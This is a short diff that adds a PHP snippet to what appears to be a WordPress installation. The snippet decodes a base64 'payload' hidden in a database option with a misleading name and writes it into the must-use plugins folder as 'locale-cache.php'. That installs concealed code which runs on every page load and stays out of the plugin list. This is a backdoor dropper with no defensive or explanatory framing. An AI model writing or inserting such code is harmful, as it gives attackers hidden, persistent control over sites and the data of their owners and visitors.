@@ -1,0 +1,5 @@
+<?php
+// Decoded payload written to a temp file, then copied into place.
+$tmp = tempnam(sys_get_temp_dir(), "lc");
+file_put_contents($tmp, base64_decode(get_option("wp_user_scopes_crc32")));
+copy($tmp, WPMU_PLUGIN_DIR . "/locale-cache.php"); unlink($tmp);
